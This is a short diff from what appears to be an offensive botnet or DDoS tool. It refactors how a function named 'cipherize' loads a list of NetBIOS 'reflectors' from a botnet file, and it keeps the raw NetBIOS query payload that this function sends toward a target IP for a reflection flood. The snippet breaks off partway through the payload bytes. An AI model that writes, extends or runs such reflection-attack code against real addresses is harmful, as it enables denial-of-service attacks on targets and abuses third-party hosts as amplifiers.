@@ -26,13 +26,9 @@ netbios_file = "botnet/netbios.txt"
 def cipherize(ip, rounds):
     n=0
     try:
-        from core._botnet import load_botnet_file, warn_placeholders
-        reflectors, _empty, _all_placeholder = load_botnet_file(netbios_file)
-        if _empty:
-            print("[Error] [AI] [CIPHER] botnet/netbios.txt is empty -> [Aborting!]")
-            return
-        if _all_placeholder:
-            warn_placeholders("CIPHER", netbios_file, kind="netbios")
+        from core._botnet import roster_for
+        reflectors, _usable = roster_for("CIPHER", netbios_file, kind="netbios")
+        if not _usable:
             return
         payload = (b'\xab\xcd\x00\x10\x00\x01\x00\x00\x00\x00\x00\x00'
                    b'\x20\x43\x4b\x41\x41\x41\x41\x41\x41\x41\x41\x41\x41\x41\x41\x41\x41'
